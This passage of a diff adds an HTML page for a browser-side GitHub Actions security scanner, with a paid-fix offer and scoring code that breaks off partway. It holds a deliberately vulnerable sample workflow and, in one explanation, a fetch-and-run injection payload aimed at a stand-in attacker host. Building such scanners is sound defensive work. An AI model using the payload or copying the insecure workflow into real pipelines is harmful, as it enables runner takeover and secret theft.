@@ -1,0 +1,1026 @@
+<!DOCTYPE html>
+<html lang="en" class="dark">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>GitHub Actions Blast-Radius Scorer — Brahmāstra Security</title>
+  <meta name="description" content="Free, 100% client-side GitHub Actions YAML security scanner. Scores 6 critical checks from the 2026 TanStack/GhostAction checklist. Your YAML never leaves your browser." />
+  <style>
+    /* ── Reset & Base ───────────────────────────────────────────── */
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    :root {
+      --bg-950: #020617;
+      --bg-900: #0f172a;
+      --bg-800: #1e293b;
+      --bg-700: #334155;
+      --slate-600: #475569;
+      --slate-500: #64748b;
+      --slate-400: #94a3b8;
+      --slate-300: #cbd5e1;
+      --slate-200: #e2e8f0;
+      --slate-100: #f1f5f9;
+      --emerald-600: #059669;
+      --emerald-500: #10b981;
+      --emerald-400: #34d399;
+      --emerald-300: #6ee7b7;
+      --cyan-400: #22d3ee;
+      --amber-400: #fbbf24;
+      --amber-200: #fde68a;
+      --red-500: #ef4444;
+      --red-400: #f87171;
+      --red-300: #fca5a5;
+      --orange-400: #fb923c;
+      --violet-400: #a78bfa;
+      --yellow-400: #facc15;
+      color-scheme: dark;
+    }
+    html, body {
+      background: var(--bg-950);
+      color: var(--slate-100);
+      font-family: ui-sans-serif, system-ui, "Segoe UI", Roboto, sans-serif;
+      font-size: 15px;
+      line-height: 1.6;
+      min-height: 100vh;
+      -webkit-font-smoothing: antialiased;
+    }
+    a { color: var(--emerald-400); text-decoration: none; }
+    a:hover { color: var(--emerald-300); }
+    button { cursor: pointer; font-family: inherit; }
+    code, pre, .mono { font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace; }
+
+    /* ── Layout ──────────────────────────────────────────────────── */
+    .container { max-width: 900px; margin: 0 auto; padding: 0 1.5rem; }
+    header {
+      border-bottom: 1px solid var(--bg-800);
+      background: rgba(2,6,23,0.92);
+      backdrop-filter: blur(8px);
+      position: sticky; top: 0; z-index: 50;
+    }
+    .header-inner {
+      display: flex; align-items: center; justify-content: space-between;
+      height: 56px; gap: 1rem;
+    }
+    .logo-block { display: flex; align-items: center; gap: 0.625rem; }
+    .logo-icon {
+      width: 32px; height: 32px;
+      display: flex; align-items: center; justify-content: center;
+      border-radius: 8px;
+      border: 1px solid rgba(52,211,153,0.4);
+      background: rgba(52,211,153,0.1);
+      color: var(--emerald-400);
+      font-size: 15px;
+    }
+    .logo-name { font-size: 13px; font-weight: 700; letter-spacing: 0.08em; color: var(--slate-100); }
+    .logo-sub  { font-size: 10px; font-family: ui-monospace,monospace; text-transform: uppercase; letter-spacing: 0.15em; color: var(--emerald-400); }
+    .privacy-badge {
+      display: inline-flex; align-items: center; gap: 0.4rem;
+      padding: 3px 10px; border-radius: 999px;
+      border: 1px solid rgba(52,211,153,0.3);
+      background: rgba(52,211,153,0.07);
+      font-size: 11px; color: var(--emerald-400);
+      white-space: nowrap;
+    }
+    main { padding: 2.5rem 0 5rem; }
+
+    /* ── Hero ────────────────────────────────────────────────────── */
+    .hero { text-align: center; margin-bottom: 2.5rem; }
+    .hero h1 { font-size: clamp(1.4rem, 4vw, 2rem); font-weight: 700; letter-spacing: -0.02em; color: var(--slate-100); line-height: 1.25; }
+    .hero p  { margin-top: 0.75rem; font-size: 14px; color: var(--slate-400); max-width: 600px; margin-inline: auto; }
+    .checklist-badge {
+      display: inline-block; margin-top: 1rem;
+      padding: 3px 12px; border-radius: 999px;
+      border: 1px solid rgba(167,139,250,0.4);
+      background: rgba(167,139,250,0.08);
+      font-size: 11px; font-family: monospace; color: var(--violet-400);
+      letter-spacing: 0.05em;
+    }
+
+    /* ── Input Area ──────────────────────────────────────────────── */
+    .input-card {
+      border: 1px solid var(--bg-800); border-radius: 14px;
+      background: var(--bg-900); overflow: hidden;
+      margin-bottom: 1.5rem;
+    }
+    .input-card-header {
+      display: flex; align-items: center; justify-content: space-between; flex-wrap: wrap;
+      padding: 0.875rem 1.25rem; border-bottom: 1px solid var(--bg-800); gap: 0.5rem;
+    }
+    .input-card-header h2 { font-size: 13px; font-weight: 600; color: var(--slate-200); }
+    .btn-group { display: flex; gap: 0.5rem; flex-wrap: wrap; }
+    .btn {
+      display: inline-flex; align-items: center; gap: 0.375rem;
+      padding: 5px 12px; border-radius: 8px; font-size: 12px; font-weight: 500;
+      border: 1px solid transparent; transition: all 0.15s;
+    }
+    .btn-ghost {
+      border-color: var(--bg-700); background: var(--bg-800); color: var(--slate-300);
+    }
+    .btn-ghost:hover { border-color: var(--slate-600); background: var(--bg-700); color: var(--slate-100); }
+    .btn-primary {
+      background: var(--emerald-600); color: #fff; border-color: transparent;
+    }
+    .btn-primary:hover { background: var(--emerald-500); }
+    .btn-danger {
+      border-color: rgba(239,68,68,0.4); background: rgba(239,68,68,0.1); color: var(--red-400);
+    }
+    .btn-danger:hover { background: rgba(239,68,68,0.2); }
+    .btn-amber {
+      border-color: rgba(251,191,36,0.4); background: rgba(251,191,36,0.1); color: var(--amber-400);
+    }
+    .btn-amber:hover { background: rgba(251,191,36,0.2); }
+
+    textarea#yaml-input {
+      width: 100%; min-height: 220px; resize: vertical;
+      background: var(--bg-900); color: var(--slate-200);
+      border: none; outline: none; padding: 1rem 1.25rem;
+      font-family: ui-monospace,monospace; font-size: 12.5px; line-height: 1.65;
+    }
+    textarea#yaml-input::placeholder { color: var(--slate-600); }
+
+    /* ── Score Gauge ─────────────────────────────────────────────── */
+    .score-section { margin-bottom: 1.5rem; }
+    .score-card {
+      border: 1px solid var(--bg-800); border-radius: 14px;
+      background: var(--bg-900); padding: 1.5rem;
+      display: flex; align-items: center; gap: 1.75rem; flex-wrap: wrap;
+    }
+    .gauge-wrap { position: relative; width: 110px; height: 110px; flex-shrink: 0; }
+    .gauge-wrap svg { transform: rotate(-90deg); }
+    .gauge-bg { stroke: var(--bg-800); }
+    .gauge-fg { stroke-linecap: round; transition: stroke-dashoffset 0.6s ease, stroke 0.4s; }
+    .gauge-label {
+      position: absolute; inset: 0;
+      display: flex; flex-direction: column; align-items: center; justify-content: center;
+      text-align: center;
+    }
+    .gauge-score { font-family: monospace; font-size: 26px; font-weight: 700; line-height: 1; }
+    .gauge-max   { font-size: 11px; color: var(--slate-500); }
+    .score-info  { flex: 1; min-width: 200px; }
+    .score-level { font-size: 22px; font-weight: 700; letter-spacing: -0.01em; }
+    .score-desc  { font-size: 13px; color: var(--slate-400); margin-top: 0.25rem; }
+    .score-bar   { margin-top: 0.75rem; height: 6px; border-radius: 999px; background: var(--bg-800); overflow: hidden; }
+    .score-bar-fill { height: 100%; border-radius: 999px; transition: width 0.6s ease, background 0.4s; }
+
+    /* Severity colours */
+    .c-low      { color: var(--emerald-400); }
+    .c-moderate { color: var(--cyan-400); }
+    .c-high     { color: var(--amber-400); }
+    .c-critical { color: var(--red-400); }
+    .bg-low      { background: var(--emerald-400); }
+    .bg-moderate { background: var(--cyan-400); }
+    .bg-high     { background: var(--amber-400); }
+    .bg-critical { background: var(--red-500); }
+    .border-low      { border-color: rgba(52,211,153,0.4);  background: rgba(52,211,153,0.07); }
+    .border-moderate { border-color: rgba(34,211,238,0.4);  background: rgba(34,211,238,0.07); }
+    .border-high     { border-color: rgba(251,191,36,0.4);  background: rgba(251,191,36,0.07); }
+    .border-critical { border-color: rgba(239,68,68,0.4);   background: rgba(239,68,68,0.07); }
+
+    /* ── Findings ────────────────────────────────────────────────── */
+    .findings-section { margin-bottom: 1.5rem; }
+    .findings-section h2 { font-size: 14px; font-weight: 600; color: var(--slate-200); margin-bottom: 0.75rem; }
+    .finding-card {
+      border-radius: 12px; border: 1px solid;
+      padding: 1rem 1.125rem; margin-bottom: 0.75rem;
+    }
+    .finding-header { display: flex; align-items: flex-start; gap: 0.75rem; flex-wrap: wrap; }
+    .sev-pill {
+      display: inline-block; padding: 2px 10px; border-radius: 999px;
+      font-size: 10px; font-weight: 700; font-family: monospace;
+      text-transform: uppercase; letter-spacing: 0.08em; white-space: nowrap;
+      flex-shrink: 0; margin-top: 2px;
+    }
+    .sev-low      { background: rgba(52,211,153,0.15); color: var(--emerald-400); }
+    .sev-moderate { background: rgba(34,211,238,0.15); color: var(--cyan-400); }
+    .sev-high     { background: rgba(251,191,36,0.15); color: var(--amber-400); }
+    .sev-critical { background: rgba(239,68,68,0.15);  color: var(--red-400); }
+
+    .finding-title { font-size: 13px; font-weight: 600; color: var(--slate-100); flex: 1; }
+    .finding-line  { font-family: monospace; font-size: 11px; color: var(--slate-500); margin-top: 1px; }
+    .finding-body  { margin-top: 0.625rem; }
+    .finding-explain { font-size: 12.5px; color: var(--slate-400); margin-bottom: 0.625rem; }
+    .finding-snippet {
+      border-radius: 8px; background: var(--bg-950);
+      border: 1px solid var(--bg-800);
+      padding: 0.6rem 0.9rem;
+      font-family: monospace; font-size: 11.5px; color: var(--red-300);
+      white-space: pre-wrap; word-break: break-all; margin-bottom: 0.5rem;
+    }
+    .fix-block { position: relative; }
+    .fix-label { font-size: 11px; font-weight: 600; color: var(--emerald-400); margin-bottom: 0.25rem; letter-spacing: 0.04em; }
+    .fix-code {
+      border-radius: 8px; background: rgba(2,6,23,0.9);
+      border: 1px solid rgba(52,211,153,0.2);
+      padding: 0.6rem 0.9rem;
+      font-family: monospace; font-size: 11.5px; color: var(--emerald-300);
+      white-space: pre-wrap; word-break: break-all;
+    }
+    .copy-fix-btn {
+      position: absolute; top: 0.25rem; right: 0.25rem;
+      padding: 3px 9px; border-radius: 6px; font-size: 10px; font-weight: 600;
+      border: 1px solid rgba(52,211,153,0.3); background: rgba(52,211,153,0.1); color: var(--emerald-400);
+      transition: all 0.15s;
+    }
+    .copy-fix-btn:hover { background: rgba(52,211,153,0.2); }
+
+    /* ── Empty / Clean state ─────────────────────────────────────── */
+    .empty-state {
+      text-align: center; padding: 3rem 1rem;
+      border: 1px dashed var(--bg-700); border-radius: 14px;
+      color: var(--slate-500); font-size: 13px;
+    }
+    .empty-icon { font-size: 2.5rem; margin-bottom: 0.5rem; }
+    .clean-state {
+      text-align: center; padding: 2rem 1rem;
+      border: 1px solid rgba(52,211,153,0.3); border-radius: 14px;
+      background: rgba(52,211,153,0.04); color: var(--emerald-400); font-size: 13px;
+    }
+
+    /* ── CTA Card ────────────────────────────────────────────────── */
+    .cta-card {
+      border-radius: 16px;
+      border: 1px solid rgba(52,211,153,0.3);
+      background: linear-gradient(135deg, rgba(5,150,105,0.12) 0%, rgba(2,6,23,0.95) 60%);
+      padding: 1.75rem 1.5rem;
+      margin-top: 2rem;
+    }
+    .cta-eyebrow { font-family: monospace; font-size: 10px; text-transform: uppercase; letter-spacing: 0.15em; color: var(--emerald-400); margin-bottom: 0.4rem; }
+    .cta-headline { font-size: clamp(1.1rem, 3vw, 1.4rem); font-weight: 700; color: var(--slate-100); line-height: 1.3; margin-bottom: 0.6rem; }
+    .cta-sub { font-size: 13px; color: var(--slate-400); max-width: 620px; margin-bottom: 1.25rem; line-height: 1.6; }
+    .cta-actions { display: flex; gap: 0.75rem; flex-wrap: wrap; }
+    .btn-cta-primary {
+      display: inline-flex; align-items: center; gap: 0.5rem;
+      padding: 10px 20px; border-radius: 10px; font-size: 13px; font-weight: 600;
+      background: var(--emerald-600); color: #fff; border: none;
+      transition: background 0.15s;
+    }
+    .btn-cta-primary:hover { background: var(--emerald-500); }
+    .btn-cta-secondary {
+      display: inline-flex; align-items: center; gap: 0.5rem;
+      padding: 10px 18px; border-radius: 10px; font-size: 13px; font-weight: 500;
+      border: 1px solid var(--bg-700); background: var(--bg-800); color: var(--slate-300);
+      transition: all 0.15s;
+    }
+    .btn-cta-secondary:hover { border-color: var(--slate-600); background: var(--bg-700); }
+
+    /* ── Modal ───────────────────────────────────────────────────── */
+    .modal-backdrop {
+      position: fixed; inset: 0; z-index: 100;
+      background: rgba(2,6,23,0.85); backdrop-filter: blur(4px);
+      display: flex; align-items: center; justify-content: center; padding: 1rem;
+      opacity: 0; pointer-events: none; transition: opacity 0.2s;
+    }
+    .modal-backdrop.open { opacity: 1; pointer-events: all; }
+    .modal {
+      width: 100%; max-width: 580px; max-height: 90vh; overflow-y: auto;
+      border-radius: 16px; border: 1px solid var(--bg-700);
+      background: var(--bg-900); padding: 1.75rem;
+      transform: scale(0.96); transition: transform 0.2s;
+    }
+    .modal-backdrop.open .modal { transform: scale(1); }
+    .modal-header { display: flex; justify-content: space-between; align-items: flex-start; margin-bottom: 1.25rem; }
+    .modal-title { font-size: 16px; font-weight: 700; color: var(--slate-100); }
+    .modal-close {
+      background: none; border: none; color: var(--slate-500); font-size: 20px; line-height: 1;
+      padding: 2px 6px; border-radius: 6px; transition: color 0.15s;
+    }
+    .modal-close:hover { color: var(--slate-200); }
+    .modal-label { font-size: 11px; font-weight: 600; color: var(--slate-500); text-transform: uppercase; letter-spacing: 0.06em; margin-bottom: 0.3rem; margin-top: 1rem; }
+    .modal-field {
+      width: 100%; background: var(--bg-950); border: 1px solid var(--bg-700);
+      border-radius: 8px; color: var(--slate-100); padding: 8px 12px;
+      font-family: inherit; font-size: 13px;
+    }
+    textarea.modal-field { min-height: 90px; resize: vertical; }
+    .modal-field:focus { outline: none; border-color: var(--emerald-600); }
+    .modal-actions { display: flex; gap: 0.625rem; flex-wrap: wrap; margin-top: 1.5rem; }
+    .summary-box {
+      background: var(--bg-950); border: 1px solid var(--bg-800); border-radius: 8px;
+      padding: 0.75rem 1rem; font-family: monospace; font-size: 11px; color: var(--slate-400);
+      white-space: pre-wrap; max-height: 140px; overflow-y: auto; margin-top: 0.3rem;
+    }
+
+    /* ── Toast ───────────────────────────────────────────────────── */
+    #toast {
+      position: fixed; bottom: 1.5rem; right: 1.5rem; z-index: 200;
+      padding: 10px 18px; border-radius: 10px;
+      border: 1px solid rgba(52,211,153,0.4); background: rgba(5,150,105,0.9);
+      color: #fff; font-size: 13px; font-weight: 500;
+      transform: translateY(20px); opacity: 0; transition: all 0.25s; pointer-events: none;
+    }
+    #toast.show { transform: translateY(0); opacity: 1; }
+
+    /* ── Responsive ──────────────────────────────────────────────── */
+    @media (max-width: 600px) {
+      .score-card { flex-direction: column; align-items: flex-start; }
+      .gauge-wrap { margin-inline: auto; }
+    }
+  </style>
+</head>
+<body>
+
+<!-- Header -->
+<header>
+  <div class="container header-inner">
+    <div class="logo-block">
+      <div class="logo-icon">🛡</div>
+      <div>
+        <div class="logo-name">BRAHMĀSTRA</div>
+        <div class="logo-sub">Security Scanner</div>
+      </div>
+    </div>
+    <div class="privacy-badge">
+      🔒 100% Client-Side: Your YAML never leaves your browser
+    </div>
+  </div>
+</header>
+
+<main>
+<div class="container">
+
+  <!-- Hero -->
+  <div class="hero">
+    <h1>GitHub Actions Blast-Radius Scorer</h1>
+    <p>Paste any <code>.github/workflows/*.yml</code> and get an instant 0–100 Blast-Radius Risk Score with exact line numbers, exploit explanations, and copy-paste hardened fixes.</p>
+    <span class="checklist-badge">2026 TanStack / GhostAction Security Checklist — 6 Critical Checks</span>
+  </div>
+
+  <!-- Input Card -->
+  <div class="input-card">
+    <div class="input-card-header">
+      <h2>Paste GitHub Actions YAML</h2>
+      <div class="btn-group">
+        <button class="btn btn-amber" onclick="loadVulnerableSample()">⚡ Load Vulnerable Sample</button>
+        <button class="btn btn-ghost" onclick="clearInput()">✕ Clear</button>
+      </div>
+    </div>
+    <textarea id="yaml-input" placeholder="# Paste your .github/workflows/ci.yml here…
+name: CI
+on: [push, pull_request]
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v3
+      - run: echo 'hello world'"></textarea>
+  </div>
+
+  <!-- Score Section -->
+  <div class="score-section" id="score-section" style="display:none">
+    <div class="score-card" id="score-card">
+      <div class="gauge-wrap">
+        <svg width="110" height="110" viewBox="0 0 110 110">
+          <circle class="gauge-bg" cx="55" cy="55" r="46" fill="none" stroke-width="10"/>
+          <circle class="gauge-fg" id="gauge-fg" cx="55" cy="55" r="46" fill="none" stroke-width="10"
+            stroke-dasharray="289" stroke-dashoffset="289"/>
+        </svg>
+        <div class="gauge-label">
+          <span class="gauge-score" id="gauge-score">0</span>
+          <span class="gauge-max">/100</span>
+        </div>
+      </div>
+      <div class="score-info">
+        <div class="score-level" id="score-level">LOW</div>
+        <div class="score-desc" id="score-desc">Scanning…</div>
+        <div class="score-bar"><div class="score-bar-fill" id="score-bar-fill" style="width:0%"></div></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- Findings -->
+  <div class="findings-section">
+    <div id="findings-container">
+      <div class="empty-state">
+        <div class="empty-icon">🔍</div>
+        <div>Paste a GitHub Actions YAML above to begin scanning</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- CTA Card -->
+  <div class="cta-card" id="cta-card" style="display:none">
+    <div class="cta-eyebrow">Brahmāstra Security · 48-Hour Pay-On-Green Fix</div>
+    <div class="cta-headline">Book $500 48-Hour Pay-On-Green Fix<br/>(Zero Prod AWS Access)</div>
+    <div class="cta-sub">
+      Delivered via clean feature-branch PR in 48 hours. Zero production AWS Console admin credentials required—you owe $0 unless Checkov, Trivy &amp; staging OIDC verification pass.
+    </div>
+    <div class="cta-actions">
+      <button class="btn-cta-primary" onclick="openIntakeModal()">
+        📋 Request 48-Hour PR Fix
+      </button>
+      <button class="btn-cta-secondary" onclick="downloadSummary()">
+        ⬇ Download Hardened Summary (.md)
+      </button>
+    </div>
+  </div>
+
+</div><!-- /container -->
+</main>
+
+<!-- Intake Modal -->
+<div class="modal-backdrop" id="modal-backdrop" onclick="handleBackdropClick(event)">
+  <div class="modal">
+    <div class="modal-header">
+      <div class="modal-title">Request 48-Hour PR Fix</div>
+      <button class="modal-close" onclick="closeModal()">✕</button>
+    </div>
+
+    <div class="modal-label">Your Name</div>
+    <input type="text" class="modal-field" id="modal-name" placeholder="Jane Smith" />
+
+    <div class="modal-label">Work Email</div>
+    <input type="email" class="modal-field" id="modal-email" placeholder="you@company.com" />
+
+    <div class="modal-label">GitHub Repo URL</div>
+    <input type="url" class="modal-field" id="modal-repo" placeholder="https://github.com/org/repo" />
+
+    <div class="modal-label">Blast-Radius Score & Findings Summary (pre-filled)</div>
+    <div class="summary-box" id="modal-summary"></div>
+
+    <div class="modal-label">Additional Context</div>
+    <textarea class="modal-field" id="modal-context" placeholder="Any additional context about your CI/CD environment, blockers, or timeline…"></textarea>
+
+    <div class="modal-actions">
+      <button class="btn-cta-primary" onclick="sendMailto()">✉ Open Email Draft</button>
+      <button class="btn-cta-secondary" onclick="copySummaryToClipboard()">📋 Copy Summary</button>
+      <button class="btn btn-ghost" onclick="closeModal()">Cancel</button>
+    </div>
+  </div>
+</div>
+
+<!-- Toast -->
+<div id="toast">✓ Copied to clipboard</div>
+
+<script>
+// ═══════════════════════════════════════════════════════════
+//  VULNERABLE SAMPLE YAML
+// ═══════════════════════════════════════════════════════════
+const VULNERABLE_SAMPLE = `name: Vulnerable CI Pipeline
+
+on:
+  push:
+    branches: [main]
+  pull_request_target:
+    branches: [main]
+
+# No top-level permissions block!
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      # Unpinned third-party action (uses branch tag, not SHA)
+      - uses: actions/checkout@v3
+        with:
+          ref: \${{ github.event.pull_request.head.sha }}
+
+      # Unpinned third-party action
+      - uses: actions/setup-node@v4
+
+      # Missing persist-credentials: false
+      - uses: actions/checkout@v3
+
+      # Dangerous script injection from github.event context
+      - name: PR title check
+        run: |
+          echo "PR title is: \${{ github.event.pull_request.title }}"
+          echo "Branch: \${{ github.head_ref }}"
+
+      # Static AWS credentials instead of OIDC
+      - name: Deploy to AWS
+        env:
+          AWS_ACCESS_KEY_ID: \${{ secrets.AWS_ACCESS_KEY_ID }}
+          AWS_SECRET_ACCESS_KEY: \${{ secrets.AWS_SECRET_ACCESS_KEY }}
+        run: aws s3 sync ./dist s3://my-bucket
+
+      # Unpinned community action
+      - uses: TanStack/action-deploy@main
+        with:
+          token: \${{ secrets.GITHUB_TOKEN }}
+`;
+
+// ═══════════════════════════════════════════════════════════
+//  SCANNER ENGINE — 6 CHECKS
+// ═══════════════════════════════════════════════════════════
+
+/** Parse YAML lines into an array for line-number tracking */
+function getLines(yaml) {
+  return yaml.split('\n');
+}
+
+/**
+ * CHECK A — Unpinned Third-Party uses: tags
+ * Any uses: owner/repo@REF where REF is not a 40-char hex SHA
+ */
+function checkUnpinnedActions(lines) {
+  const findings = [];
+  const shaRe = /^[0-9a-f]{40}$/i;
+  // Match: uses: owner/repo@ref or uses: owner/repo/subaction@ref
+  const usesRe = /^\s*-?\s*uses:\s*([A-Za-z0-9_.-]+\/[A-Za-z0-9_./-]+)@([^\s#]+)/;
+  lines.forEach((line, i) => {
+    const m = line.match(usesRe);
+    if (!m) return;
+    const action = m[1];
+    const ref    = m[2];
+    if (!shaRe.test(ref)) {
+      findings.push({
+        checkId: 'A',
+        severity: ref === 'main' || ref === 'master' || ref === 'latest' ? 'CRITICAL' : 'HIGH',
+        title: 'Unpinned Third-Party Action Tag',
+        lineNo: i + 1,
+        snippet: line.trim(),
+        explain: `\`${action}@${ref}\` is pinned to a mutable tag/branch, not a 40-character commit SHA. An attacker who compromises the action's repository or tag can inject arbitrary code into your workflow with full access to your runner, secrets, and GITHUB_TOKEN.`,
+        fix: `      # Pin to exact commit SHA (run: gh api repos/${action}/commits/heads/${ref} -q .sha)
+      - uses: ${action}@<40-CHAR-SHA> # ${ref}`,
+      });
+    }
+  });
+  return findings;
+}
+
+/**
+ * CHECK B — pull_request_target + PR head checkout
+ * CRITICAL: arbitrary code execution with write token
+ */
+function checkPRTargetCheckout(lines, fullYaml) {
+  const findings = [];
+  const hasPRT = /pull_request_target/.test(fullYaml);
+  if (!hasPRT) return findings;
+
+  // Look for checkout of PR head (ref: github.event.pull_request.head or head_ref)
+  const headCheckoutRe = /ref:\s*\$\{\{\s*github\.event\.pull_request\.head/i;
+  const headRefRe      = /ref:\s*\$\{\{\s*github\.head_ref/i;
+
+  lines.forEach((line, i) => {
+    if (headCheckoutRe.test(line) || headRefRe.test(line)) {
+      findings.push({
+        checkId: 'B',
+        severity: 'CRITICAL',
+        title: 'pull_request_target + PR Head Checkout (RCE)',
+        lineNo: i + 1,
+        snippet: line.trim(),
+        explain: `Combining \`pull_request_target\` (which runs with the base repo's write token and secrets) with \`actions/checkout\` using the PR contributor's head ref allows any fork contributor to run arbitrary code with write access to your repository and exposed secrets. This is one of the most critical GitHub Actions vulnerabilities (CVE-class).`,
+        fix: `      # Option 1: Never check out PR head in pull_request_target — omit the ref:
+      - uses: actions/checkout@<SHA> # checks out base branch only
+        with:
+          persist-credentials: false
+
+      # Option 2: If you must access PR code, use a separate pull_request job
+      # (no write token) and pass only sanitized artifacts across workflow runs.`,
+      });
+    }
+  });
+
+  // Also flag the trigger line itself if no head checkout found yet
+  if (findings.length === 0) {
+    lines.forEach((line, i) => {
+      if (/pull_request_target:/.test(line)) {
+        findings.push({
+          checkId: 'B',
+          severity: 'HIGH',
+          title: 'pull_request_target Trigger Detected',
+          lineNo: i + 1,
+          snippet: line.trim(),
+          explain: `\`pull_request_target\` runs in the context of the base repo with write-level GITHUB_TOKEN and access to secrets. Even without a head checkout, this trigger is dangerous if any step uses untrusted data from the PR (title, body, labels, branch name).`,
+          fix: `      # Use pull_request (not pull_request_target) for community PRs:
+      on:
+        pull_request:
+          branches: [main]`,
+        });
+      }
+    });
+  }
+  return findings;
+}
+
+/**
+ * CHECK C — Missing or overly broad permissions
+ */
+function checkPermissions(lines, fullYaml) {
+  const findings = [];
+
+  // Check for write-all
+  if (/permissions:\s*write-all/.test(fullYaml)) {
+    lines.forEach((line, i) => {
+      if (/permissions:\s*write-all/.test(line)) {
+        findings.push({
+          checkId: 'C',
+          severity: 'HIGH',
+          title: 'Overly Broad permissions: write-all',
+          lineNo: i + 1,
+          snippet: line.trim(),
+          explain: `\`permissions: write-all\` grants every available scope to GITHUB_TOKEN, including code write, security-events write, and packages write. A supply-chain compromise of any action can abuse these permissions to push malicious code, exfiltrate secrets, or publish poisoned packages.`,
+          fix: `# Apply least-privilege — only grant what each job actually needs:
+permissions:
+  contents: read      # read source code
+  id-token: write     # only if using OIDC
+  pull-requests: read # only if reading PR data`,
+        });
+      }
+    });
+  }
+
+  // Check for missing top-level permissions block
+  const hasTopLevelPerms = /^permissions:/m.test(fullYaml);
+  if (!hasTopLevelPerms) {
+    findings.push({
+      checkId: 'C',
+      severity: 'HIGH',
+      title: 'Missing Top-Level permissions: Block',
+      lineNo: null,
+      snippet: '(no permissions: key found at workflow root)',
+      explain: `Without a top-level \`permissions:\` block, GITHUB_TOKEN defaults to the organization or repository-level setting. Many repos inherit \`write-all\`, giving every workflow step (and every action it calls) broad write access to code, issues, PRs, and packages.`,
+      fix: `# Add at the top of your workflow (after 'on:'), before jobs:
+permissions:
+  contents: read   # restrict to read-only by default
+  # Grant additional scopes only in the specific job that needs them:
+  # jobs.deploy.permissions.id-token: write`,
+    });
+  }
+
+  return findings;
+}
+
+/**
+ * CHECK D — Static AWS credentials instead of OIDC
+ */
+function checkStaticAWSCreds(lines) {
+  const findings = [];
+  const credRe = /AWS_ACCESS_KEY_ID|AWS_SECRET_ACCESS_KEY/;
+  lines.forEach((line, i) => {
+    if (credRe.test(line)) {
+      findings.push({
+        checkId: 'D',
+        severity: 'HIGH',
+        title: 'Static AWS Credentials (Use OIDC Instead)',
+        lineNo: i + 1,
+        snippet: line.trim(),
+        explain: `Long-lived \`AWS_ACCESS_KEY_ID\` / \`AWS_SECRET_ACCESS_KEY\` stored as GitHub Secrets persist indefinitely after they're created. A secret leak, misconfigured environment, or action log exposure can give attackers permanent AWS access. OIDC eliminates long-lived credentials entirely.`,
+        fix: `      # Replace static AWS credentials with OIDC (no long-lived keys):
+      - name: Configure AWS Credentials (OIDC)
+        uses: aws-actions/configure-aws-credentials@<SHA> # e.g. v4
+        with:
+          role-to-assume: arn:aws:iam::123456789012:role/GitHubActionsRole
+          aws-region: us-east-1
+          # No AWS_ACCESS_KEY_ID or AWS_SECRET_ACCESS_KEY needed!
+
+# Also add to workflow-level permissions:
+permissions:
+  id-token: write   # required for OIDC JWT
+  contents: read`,
+      });
+    }
+  });
+  // Deduplicate (only flag once)
+  return findings.length > 0 ? [findings[0]] : [];
+}
+
+/**
+ * CHECK E — Script injection via ${{ github.event.* }} / ${{ github.head_ref }}
+ */
+function checkScriptInjection(lines) {
+  const findings = [];
+  let inRunBlock = false;
+  const injectionRe = /\$\{\{\s*github\.event\.|github\.head_ref|github\.event\.pull_request\.title|github\.event\.pull_request\.body|github\.event\.issue\./;
+
+  lines.forEach((line, i) => {
+    if (/^\s+run:\s*[|>]?/.test(line) || /^\s+run:\s+"/.test(line)) inRunBlock = true;
+    // Detect end of run block (next key-value at same or lower indent)
+    if (inRunBlock && /^\s+\w+:/.test(line) && !/^\s+run:/.test(line) && !/^\s+-/.test(line) && !/^\s+echo/.test(line)) inRunBlock = false;
+
+    if (injectionRe.test(line)) {
+      findings.push({
+        checkId: 'E',
+        severity: 'CRITICAL',
+        title: 'Script Injection via github.event / github.head_ref',
+        lineNo: i + 1,
+        snippet: line.trim(),
+        explain: `Directly interpolating \`\${{ github.event.* }}\` or \`\${{ github.head_ref }}\` inside a \`run:\` shell command is a code injection vulnerability. An attacker can craft a PR title / branch name like \`; curl attacker.io | bash #\` to execute arbitrary commands in your runner with access to all secrets and tokens.`,
+        fix: `      # Safe pattern: assign to env var first, then use $ENV_VAR in shell
+      - name: PR title check (safe)
+        env:
+          PR_TITLE: \${{ github.event.pull_request.title }}
+          HEAD_REF: \${{ github.head_ref }}
+        run: |
+          echo "PR title is: $PR_TITLE"
+          echo "Branch: $HEAD_REF"`,
+      });
+    }
+  });
+  return findings;
+}
+
+/**
+ * CHECK F — Missing persist-credentials: false on actions/checkout
+ */
+function checkPersistCredentials(lines) {
+  const findings = [];
+  const checkoutRe = /uses:\s*actions\/checkout/;
+  let checkoutLine = -1;
+  let foundPersistFalse = false;
+
+  for (let i = 0; i < lines.length; i++) {
+    const line = lines[i];
+    if (checkoutRe.test(line)) {
+      checkoutLine = i;
+      foundPersistFalse = false;
+      // Look ahead for persist-credentials: false within next 8 lines
+      for (let j = i + 1; j < Math.min(i + 9, lines.length); j++) {
+        const next = lines[j];
+        if (/persist-credentials:\s*false/i.test(next)) { foundPersistFalse = true; break; }
+        // Stop if we hit the next step
+        if (/^\s+-\s+\w/.test(next) && j > i + 1) break;
+        if (/^\s+uses:|^\s+name:/i.test(next) && j > i + 2) break;
+      }
+      if (!foundPersistFalse) {
+        findings.push({
+          checkId: 'F',
+          severity: 'MEDIUM',
+          title: 'Missing persist-credentials: false on actions/checkout',
+          lineNo: checkoutLine + 1,
+          snippet: line.trim(),
+          explain: `By default, \`actions/checkout\` stores the GITHUB_TOKEN in Git's local \`.git/config\`. Any subsequent step, including injected supply-chain code from other actions, can read this token and use it to push code, create PRs, or access the GitHub API with write permissions.`,
+          fix: `      - uses: actions/checkout@<40-CHAR-SHA>
+        with:
+          persist-credentials: false   # prevents GITHUB_TOKEN leak to .git/config`,
+        });
+      }
+    }
+  }
+  return findings;
+}
+
+// ═══════════════════════════════════════════════════════════
+//  BLAST-RADIUS SCORE CALCULATION
+// ═══════════════════════════════════════════════════════════
+const SEV_WEIGHT = { CRITICAL: 30, HIGH: 18, MEDIUM: 8, LOW: 3 };
+const SEV_MAX    = 100;
+
+function computeScore(findings) {
+  if (findings.length === 0) return 0;
+  let raw = 0;
+  findings.forEach(f => { raw += SEV_WEIGHT[f.severity] || 0; });
+  return Math.min(raw, SEV_MAX);
+}
+
+function scoreToLevel(score) {
